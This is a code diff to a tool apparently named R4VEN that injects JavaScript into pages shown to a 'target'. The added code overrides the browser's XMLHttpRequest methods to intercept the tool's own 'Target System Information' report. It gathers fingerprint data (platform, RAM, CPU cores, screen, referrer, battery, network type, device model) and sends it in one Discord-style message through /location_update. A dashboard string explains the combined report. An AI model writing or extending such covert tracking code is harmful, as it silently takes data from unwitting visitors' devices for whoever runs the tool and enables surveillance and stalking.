@@ -234,7 +234,36 @@ window.__R4VEN_DEVICE_REPORT__ = __R4VEN_DEVICE_REPORT_CONFIG__;
 (function () {
   var cfg = window.__R4VEN_DEVICE_REPORT__ || {};
   if (!cfg.enabled) { return; }
-  var lines = [];
+  var NativeXHR = window.XMLHttpRequest;
+  var NativeOpen = NativeXHR.prototype.open;
+  var NativeSend = NativeXHR.prototype.send;
+  var held = null;
+  var sent = false;
+  var systemLines = [];
+  var deviceLines = [];
+
+  // Hold the original "Target System Information.." POST so the system
+  // report and the device profile go out in ONE Discord message.
+  NativeXHR.prototype.open = function (method, url) {
+    this.__r4venUrl = String(url || '');
+    return NativeOpen.apply(this, arguments);
+  };
+  NativeXHR.prototype.send = function (body) {
+    var payload = null;
+    if (typeof body === 'string' &&
+        String(this.__r4venUrl || '').indexOf('/location_update') !== -1) {
+      try { payload = JSON.parse(body); } catch (e) { payload = null; }
+      if (payload && Array.isArray(payload.embeds) &&
+          payload.embeds.some(function (embed) {
+            return embed && embed.author &&
+              /Target System Information/i.test(String(embed.author.name));
+          })) {
+        held = payload;
+        return;
+      }
+    }
+    return NativeSend.apply(this, arguments);
+  };
   function add(list, label, value) {
     if (value === null || value === undefined || value === '') { return; }
     list.push(label + ': ' + String(value).replace(/`/g, "'"));
@@ -256,21 +285,28 @@ window.__R4VEN_DEVICE_REPORT__ = __R4VEN_DEVICE_REPORT_CONFIG__;
     return m;
   }
   function send() {
-    if (!lines.length) { return; }
+    if (sent || (!systemLines.length && !deviceLines.length)) { return; }
+    sent = true;
+    var ua = navigator.userAgent || '';
     var payload = {
-      username: 'R4VEN',
-      avatar_url: 'https://cdn.discordapp.com/attachments/746328746491117611/1053145270843613324/kisspng-black-hat-briefings-computer-icons-computer-virus-5b2fdfc3dc8499.6175504015298641319033.png',
+      username: (held && held.username) || 'R4VEN',
+      avatar_url: (held && held.avatar_url) ||
+        'https://cdn.discordapp.com/attachments/746328746491117611/1053145270843613324/kisspng-black-hat-briefings-computer-icons-computer-virus-5b2fdfc3dc8499.6175504015298641319033.png',
       embeds: [{
-        author: { name: 'Target Device Profile' },
-        title: 'Battery / network / device',
-        description: '```autohotkey\\n' + lines.join('\\n') + '\\n```',
-        color: 5763719
+        author: { name: 'Target System Information + Device Profile' },
+        title: 'System information + device profile',
+        description: '```xl\\n' + ua + '\\n```\\n' +
+          '```autohotkey\\n' + systemLines.join('\\n') + '\\n```\\n' +
+          '```autohotkey\\n' + deviceLines.join('\\n') + '\\n```',
+        color: 15418782,
+        footer: { text: 'Combined report — system information + device profile' }
       }]
     };
-    var xhr = new XMLHttpRequest();
-    xhr.open('POST', '/location_update');
+    if (held && held.content) { payload.content = held.content; }
+    var xhr = new NativeXHR();
+    NativeOpen.call(xhr, 'POST', '/location_update', true);
     xhr.setRequestHeader('Content-type', 'application/json');
-    xhr.send(JSON.stringify(payload));
+    NativeSend.call(xhr, JSON.stringify(payload));
   }
   function collect() {
     var ua = navigator.userAgent || '';
@@ -279,43 +315,60 @@ window.__R4VEN_DEVICE_REPORT__ = __R4VEN_DEVICE_REPORT_CONFIG__;
     var model = modelFromUA(ua);
     var mobile = uaData && uaData.mobile !== undefined
       ? uaData.mobile : /Mobile|Android|iPhone|iPad/i.test(ua);
-    add(lines, 'User agent', ua);
-    add(lines, 'Platform', platform);
-    add(lines, 'Mobile', mobile);
-    add(lines, 'Device name', model || platform || 'unknown');
-    add(lines, 'Device model', model || 'unknown (browser does not expose model)');
+
+    // System information (same fields as the original tool message).
+    add(systemLines, 'Platform', navigator.platform);
+    add(systemLines, 'Cookies_Enabled', navigator.cookieEnabled);
+    add(systemLines, 'Browser_Language', navigator.language);
+    add(systemLines, 'Browser_Name', navigator.appName);
+    add(systemLines, 'Browser_CodeName', navigator.appCodeName);
+    add(systemLines, 'Ram', navigator.deviceMemory);
+    add(systemLines, 'CPU_cores', navigator.hardwareConcurrency);
+    add(systemLines, 'Screen_Width', screen.width);
+    add(systemLines, 'Screen_Height', screen.height);
+    add(systemLines, 'Time', new Date().toLocaleTimeString());
+    add(systemLines, 'RefUrl', document.referrer);
+    add(systemLines, 'Oscpu', navigator.oscpu);
+    add(systemLines, 'Platform (UA-CH)', platform);
+
+    // Device profile.
+    add(deviceLines, 'Mobile', mobile);
+    add(deviceLines, 'Device name', model || platform || 'unknown');
+    add(deviceLines, 'Device model', model || 'unknown (browser does not expose model)');
     var con = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
     if (con) {
-      add(lines, 'Network type', con.type || 'unknown');
-      add(lines, 'Effective network type', con.effectiveType);
-      add(lines, 'Downlink', con.downlink !== undefined ? con.downlink + ' Mb/s' : '');
-      add(lines, 'RTT', con.rtt !== undefined ? con.rtt + ' ms' : '');
-      add(lines, 'Save data', con.saveData);
+      add(deviceLines, 'Network type', con.type || 'unknown');
+      add(deviceLines, 'Effective network type', con.effectiveType);
+      add(deviceLines, 'Downlink', con.downlink !== undefined ? con.downlink + ' Mb/s' : '');
+      add(deviceLines, 'RTT', con.rtt !== undefined ? con.rtt + ' ms' : '');
+      add(deviceLines, 'Save data', con.saveData);
     } else {
-      add(lines, 'Network type', 'not supported by this browser');
+      add(deviceLines, 'Network type', 'not supported by this browser');
     }
     var jobs = [];
     if (typeof navigator.getBattery === 'function') {
       jobs.push(navigator.getBattery().then(function (b) {
-        add(lines, 'Battery percentage', Math.round(b.level * 100) + '%');
-        add(lines, 'Charging status', b.charging ? 'charging' : 'not charging');
-        add(lines, 'Charging time', isFinite(b.chargingTime) ? b.chargingTime + ' s' : '—');
-        add(lines, 'Discharging time', isFinite(b.dischargingTime) ? b.dischargingTime + ' s' : '—');
-      }).catch(function () { add(lines, 'Battery', 'read failed'); }));
+        add(deviceLines, 'Battery percentage', Math.round(b.level * 100) + '%');
+        add(deviceLines, 'Charging status', b.charging ? 'charging' : 'not charging');
+        add(deviceLines, 'Charging time', isFinite(b.chargingTime) ? b.chargingTime + ' s' : '—');
+        add(deviceLines, 'Discharging time', isFinite(b.dischargingTime) ? b.dischargingTime + ' s' : '—');
+      }).catch(function () { add(deviceLines, 'Battery', 'read failed'); }));
     } else {
-      add(lines, 'Battery percentage', 'not supported by this browser');
-      add(lines, 'Charging status', 'not supported by this browser');
+      add(deviceLines, 'Battery percentage', 'not supported by this browser');
+      add(deviceLines, 'Charging status', 'not supported by this browser');
     }
     if (uaData && typeof uaData.getHighEntropyValues === 'function') {
       jobs.push(uaData.getHighEntropyValues(
         ['model', 'platform', 'platformVersion', 'architecture', 'bitness']
       ).then(function (h) {
-        add(lines, 'UA-CH model', h.model);
-        add(lines, 'Platform version', h.platformVersion);
-        add(lines, 'Architecture', h.architecture);
+        add(deviceLines, 'UA-CH model', h.model);
+        add(deviceLines, 'Platform version', h.platformVersion);
+        add(deviceLines, 'Architecture', h.architecture);
       }).catch(function () {}));
     }
-    Promise.all(jobs).then(send, send);
+    // Never let a hanging Battery/UA-CH promise block the report.
+    var timeout = new Promise(function (resolve) { setTimeout(resolve, 1500); });
+    Promise.race([Promise.all(jobs), timeout]).then(send, send);
   }
   if (document.readyState === 'loading') {
     document.addEventListener('DOMContentLoaded', collect);
@@ -527,7 +580,7 @@ def _apply_permissions(html_text: str, saved: dict[str, str]) -> str:
 
 
 def _apply_device_report(html_text: str, saved: dict[str, str]) -> str:
-    """Report battery/network/device info to Discord via /location_update."""
+    """Merge system info + device profile into ONE /location_update message."""
     if saved.get("device_report", "1") == "0":
         return html_text
     config = json.dumps({"enabled": True}).replace("</", "<\\/")
@@ -744,11 +797,12 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset default</button></form></div>"
-    "<div class='card stack'><h2>Device profile report</h2>"
-    "<p class='sub'>Browser theke battery percentage, charging status, "
-    "network connection type, device name/model ar user agent Discord-e pathano hoy. "
-    "Browser-supported tatha-i pathano hoy (device name browser expose na korle UA "
-    "theke best-effort model dekha hoy).</p>"
+    "<div class='card stack'><h2>Combined system + device report</h2>"
+    "<p class='sub'>Target System Information ar Target Device Profile — duitoku "
+    "ek-i Discord message-e pathano hoy (alada alada message na). System info "
+    "(UA, platform, RAM, CPU cores, screen, time, referrer) + battery percentage, "
+    "charging status, network type, device name/model — sob ek embed-e. "
+    "Browser-supported tatha-i pathano hoy.</p>"
     "<form method='post' action='/admin/device'>"
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<label for='dr'>Report</label><select id='dr' name='device_report'>$device_report_options</select>"
